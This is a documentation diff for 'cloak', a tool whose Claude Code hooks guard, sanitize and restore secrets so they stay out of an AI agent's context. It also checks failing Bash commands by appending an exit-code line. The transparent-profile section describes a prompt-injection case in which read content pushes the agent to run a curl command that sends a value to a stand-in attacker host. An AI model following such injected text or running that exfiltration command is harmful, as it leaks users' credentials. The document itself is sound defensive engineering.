@@ -21,7 +21,11 @@ current hooks docs), because it's the whole ballgame:
 |---|---|---|---|
 | `PostToolUse` | **Yes — output** | `hookSpecificOutput.updatedToolOutput` | Sanitize `Read`/`Bash` output before the model sees it |
 | `PreToolUse` | **Yes — input** | `hookSpecificOutput.updatedInput` | Restore real values before a `Write`/`Edit` hits disk; or `permissionDecision: "deny"` to block a read |
+| `PostToolUseFailure` | **No** (context only) | `hookSpecificOutput.additionalContext` | Warn that a failed call's error text was not checked |
 | `UserPromptSubmit` | **No** (block only) | — | Can't rewrite a pasted prompt; can only refuse it |
+
+`PostToolUse` does not run for a failed call, so the profiles also turn a failing
+Bash command into normal output (see [Failing commands](#failing-commands)).
 
 Because `UserPromptSubmit` can't rewrite, auto-sanitizing what you paste into the chat
 box isn't possible — the best it could do is reject the message. Everything valuable
@@ -45,13 +49,24 @@ full of secrets, so radioactive files can't be pulled into context by accident:
 
 ```jsonc
 // integrations/claude-code/settings.guard.json
-{ "hooks": { "PreToolUse": [ { "matcher": "Read",
-  "hooks": [ { "type": "command", "command": "cloak hook guard" } ] } ] } }
+{ "permissions": { "allow": [ "Bash(echo -e \"\\n[exit code $?]\")" ] },
+  "hooks": {
+  "PreToolUse": [
+    { "matcher": "Read", "hooks": [ { "type": "command", "command": "cloak hook guard", "timeout": 30 } ] },
+    { "matcher": "Bash", "hooks": [ { "type": "command", "command": "cloak hook command", "timeout": 30 } ] } ],
+  "PostToolUse": [ { "matcher": "Bash|Grep|TaskOutput|BashOutput|mcp__.*",
+    "hooks": [ { "type": "command", "command": "cloak hook guard", "timeout": 30 } ] } ],
+  "PostToolUseFailure": [ { "matcher": "Bash|PowerShell|Grep|mcp__.*",
+    "hooks": [ { "type": "command", "command": "cloak hook guard", "timeout": 30 } ] } ] } }
 ```
 
 It reasons over nothing and can't corrupt anything — it either allows the read or
 blocks it with an explanation. This is the high-value, low-risk piece, and it doubles
 as a way to keep court PII / client data out of transcripts.
+
+On `Read`, the guard reads UTF-8 and UTF-16 text (with or without a byte-order mark). It
+denies PDFs (extract the text first, e.g. with `pdftotext`) and files that cannot be read
+as text. Images are not denied for being binary.
 
 The guard covers both entry points: a `PreToolUse` deny on `Read` (blocks the file
 before its content is even produced), and a `PostToolUse` withhold on `Bash`/`Grep`
@@ -74,12 +89,16 @@ the file written to disk gets the real `10.9.9.9 / admin@bank.com`.
 
 ```jsonc
 // integrations/claude-code/settings.transparent.json
-{ "hooks": {
-  "PostToolUse": [ { "matcher": "Read|Bash|Grep|mcp__.*",
-    "hooks": [ { "type": "command", "command": "cloak hook sanitize" } ] } ],
-  "PreToolUse":  [ { "matcher": "Write|Edit",
-    "hooks": [ { "type": "command", "command": "cloak hook restore" } ] } ],
-  "SessionEnd":  [ { "hooks": [ { "type": "command", "command": "cloak hook end" } ] } ] } }
+{ "permissions": { "allow": [ "Bash(echo -e \"\\n[exit code $?]\")" ] },
+  "hooks": {
+  "PostToolUse": [ { "matcher": "Read|Bash|Grep|TaskOutput|BashOutput|mcp__.*",
+    "hooks": [ { "type": "command", "command": "cloak hook sanitize", "timeout": 30 } ] } ],
+  "PostToolUseFailure": [ { "matcher": "Bash|PowerShell|Grep|mcp__.*",
+    "hooks": [ { "type": "command", "command": "cloak hook sanitize", "timeout": 30 } ] } ],
+  "PreToolUse": [
+    { "matcher": "Write|Edit", "hooks": [ { "type": "command", "command": "cloak hook restore", "timeout": 30 } ] },
+    { "matcher": "Bash", "hooks": [ { "type": "command", "command": "cloak hook command", "timeout": 30 } ] } ],
+  "SessionEnd": [ { "hooks": [ { "type": "command", "command": "cloak hook end", "timeout": 30 } ] } ] } }
 ```
 
 Two things to know before turning this on:
@@ -106,26 +125,90 @@ Two things to know before turning this on:
   restore can't re-anchor it (the engine's `reverseGaps` flags this, but the edit may
   still be wrong). Scope the matcher to diagnostic flows; don't point transparent mode
   at a refactor of secret-bearing source.
-- Restoring into shell commands (add `|Bash` to the restore matcher, e.g. to `ssh` a
-  decoyed host) **always asks for your approval**, even under bypass permissions. A
+- Restoring into shell commands (change the `Bash` entry's command from
+  `cloak hook command` to `cloak hook restore`, e.g. to `ssh` a decoyed host; never
+  have two `PreToolUse` hooks on `Bash`, since hooks run in parallel on the original
+  input) **always asks for your approval**, even under bypass permissions. A
   command can send what it receives: content the model read could prompt-inject it into
   `curl https://evil.example/?k=<decoy>`, and a silent restore would hand over the real
   value. The prompt shows the restored command; the reason names value types only, never
   values. In headless `claude -p` runs nobody can approve, so restored commands are
-  blocked there. Commands without decoys run as normal.
+  blocked there. Commands without decoys need no extra approval; they only get the
+  exit-code line described below.
 
 Don't run profiles 2 and 3 together: the guard would deny the very reads the sanitizer
 wants to transform.
 
+## Failing commands
+
+Claude Code runs `PostToolUse` only for calls that succeed. So that a failing Bash
+command is checked too, `cloak hook command` (or `cloak hook restore` on `Bash`)
+appends to the command:
+
+```bash
+git push || echo -e "\n[exit code $?]"
+```
+
+The call then ends in 0, the existing guard or sanitize hook runs on its output, and
+the status is the last line, e.g. `[exit code 1]`. A successful command prints
+nothing extra. A command that reports "no" through its status shows the line too:
+`grep` without matches ends with `[exit code 1]`. The command still runs in the same
+shell, so `cd` and `export` behave as before. A command ending in `&` is left alone.
+
+**Permission rule.** The profiles ship
+`"Bash(echo -e \"\\n[exit code $?]\")"` in `permissions.allow`, so that the appended
+`echo` does not cause a prompt of its own. It allows exactly that text and nothing
+else; your other rules still decide about your command.
+
+**Refused commands.** Some constructs end the shell before the `echo` can run, or
+would behave differently with it. These are denied with a reason:
+
+- `exit`, `exec`, `eval`, `set -u` / `set -n` (and their `-o` names), `kill` on `$$`,
+  `${var?}` / `${var:?}`, and `trap` using `exit` or `ERR`, outside a subshell;
+- `set -e` / `set -o errexit` anywhere, because shells ignore errexit on the left
+  of `||`;
+- text that cannot be read (an unclosed quote, an unterminated heredoc) or that
+  `bash -n` rejects.
+
+Rephrase by running the script in its own process: `bash -c 'set -e; make'`, or
+
+```bash
+bash <<'EOF'
+set -e
+make
+EOF
+```
+
+**Background and timeouts** (expected behaviour, on the pre-release check list):
+
+- With `run_in_background`, the command is left as it is, unless
+  `CLAUDE_CODE_DISABLE_BACKGROUND_TASKS` is `1` or `true`. Its output is expected to
+  go to a file that the model reads with `Read`, or to come from
+  `TaskOutput` / `BashOutput`; the profiles match all of these.
+- A command that times out or is interrupted is killed before the `echo` runs. It is
+  expected to arrive as `PostToolUseFailure`, so only the warning applies. If Claude
+  Code moves it to the background instead, the background rules apply.
+
+**Not covered:**
+
+- Output streamed by other tools, such as a monitor.
+- A shell ended from inside a sourced file, or by a command name built at run time:
+  only the warning applies.
+- PowerShell gets no rewrite and no output check, only the failure warning.
+- zsh-only syntax is rejected by `bash -n`, so those commands are denied.
+- Grep and MCP-tool errors: only the warning applies.
+
 ## The `cloak hook` adapter
 
-All three hook behaviors live in one CLI subcommand so the hooks need no `jq`/bash
+The hook behaviors live in one CLI subcommand so the hooks need no `jq`/bash
 glue — the config just calls `cloak hook <mode>`. It reads the Claude Code hook event
 as JSON on stdin and writes a hook response on stdout:
 
-- `cloak hook guard` — PreToolUse. Scans `tool_input.file_path`; emits a `deny` if it
-  holds secrets, otherwise nothing (allow). PostToolUse: withholds output that holds
-  secrets. **Fail-closed** on internal errors too: deny the read / withhold the output.
+- `cloak hook guard` — PreToolUse. Scans `tool_input.file_path`, read as UTF-8 or UTF-16
+  text; emits a `deny` if it holds secrets, is a PDF (extract the text first) or cannot be
+  read as text, otherwise nothing (allow). Images are not denied for being binary.
+  PostToolUse: withholds output that holds secrets. **Fail-closed** on internal errors
+  too: deny the read / withhold the output.
 - `cloak hook sanitize` — PostToolUse. Sanitizes the tool output, accumulates the
   session bridge, emits `updatedToolOutput`. **Fail-closed**: if it can't sanitize —
   including when the session env vars are missing — it withholds the text rather than
@@ -135,7 +218,13 @@ as JSON on stdin and writes a hook response on stdout:
   can't restore — env missing, wrong passphrase — it *denies* the tool call rather than
   persist decoy data into a real file (or run a command against a decoy host). A
   restored `command` returns `permissionDecision: "ask"` (see above); a call with no
-  decoys in it is a no-op.
+  decoys in it is a no-op. On `Bash` it also does what `command` does, after restoring;
+  a refused command is denied.
+- `cloak hook command` — PreToolUse on `Bash`. Appends the exit-code line, or denies a
+  command it cannot rewrite safely. Needs no session env.
+
+On a `PostToolUseFailure` event, every mode returns only a fixed warning that the
+error text was not checked.
 
 Every mode exits **2** (Claude Code's blocking error) on a malformed event or any error
 that escapes its own fail-closed path. Exit 1 would be non-blocking: the call would
@@ -168,10 +257,11 @@ written by an Edit don't flow back into context.
 npm run build:cli && npm link          # put `cloak` on PATH
 mkdir -p .claude .cloak                 # .cloak/ holds the session bridge; git-ignore it
 
-# Guard profile (recommended): copy the hooks block into .claude/settings.json
-#   from integrations/claude-code/settings.guard.json
+# Guard profile (recommended): copy the hooks block and the permissions rule into
+#   .claude/settings.json from integrations/claude-code/settings.guard.json
 
-# Transparent profile: copy settings.transparent.json's hooks block, and export:
+# Transparent profile: copy settings.transparent.json's hooks block and permissions
+# rule, and export:
 export CLOAK_SESSION_BRIDGE="$PWD/.cloak/session.cloak"
 export CLOAK_PASS="…"
 ```
